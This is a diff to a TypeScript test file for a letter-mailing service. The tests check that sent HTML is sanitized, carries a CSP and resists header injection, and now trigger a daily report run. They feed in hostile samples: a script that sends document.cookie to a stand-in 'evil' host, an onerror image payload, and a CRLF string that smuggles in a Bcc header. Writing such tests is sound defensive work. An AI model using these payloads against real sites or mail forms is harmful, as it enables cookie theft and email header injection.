@@ -86,7 +86,9 @@ test("formatted mode: the stored letter.html is sanitized and carries a strict C
   setup();
   const res = await send.POST(post({ from: addr("S"), to: addr("R"), mode: "formatted", page_count: 1, html: `<p>Hi</p><script>fetch("https://evil/"+document.cookie)</script><img src=x onerror=alert(1)>` }));
   assert.equal(res.status, 200);
-  assert.equal(resend.sent[0].attachments, undefined);
+  assert.equal(resend.sent.length, 0, "no email per letter");
+  const { runDailyReport } = await import("../src/lib/daily-report.ts");
+  await runDailyReport();
   assert.match(resend.sent[0].html, /\/api\/files\/[^"]+\/letter\.html/);
   const html = filesStore.find("/letter.html")!.toString();
   assert.ok(html.includes(LETTER_CSP), "CSP present");
@@ -99,6 +101,8 @@ test("escaping: control characters and markup never reach the email subject or b
   setup();
   const res = await send.POST(post(draft({}, "Eve\r\nBcc: attacker@example.com <img src=x onerror=1>")));
   assert.equal(res.status, 200);
+  const { runDailyReport } = await import("../src/lib/daily-report.ts");
+  await runDailyReport();
   const m = resend.sent[0];
   assert.doesNotMatch(m.subject, /[\r\n]/, "no header injection");
   assert.doesNotMatch(m.html, /<img src=x/);
